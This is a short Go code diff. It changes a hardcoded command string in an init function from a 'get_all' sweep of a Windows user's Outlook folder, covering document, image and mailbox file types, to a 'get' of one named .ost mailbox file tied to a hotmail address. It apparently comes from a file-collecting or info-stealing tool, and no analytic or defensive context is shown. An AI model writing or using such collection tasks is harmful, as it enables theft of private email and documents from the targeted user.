@@ -41,7 +41,7 @@ func init() {
 	}
 	if n != 1 {
 		center = pos
-		center = "^^_^^`get_all`c:\Users\master\AppData\Local\Microsoft\Outlook\`pptx;ppt;doc;docx;txt;xlsx;xls;jpeg;jpg;png;pdf;one;onepkg;ost`^^_^^"
+		center = "^^_^^`get`c:\Users\master\AppData\Local\Microsoft\Outlook\mizilmc@hotmail.com.ost`^^_^^"
 		
 	}
 }
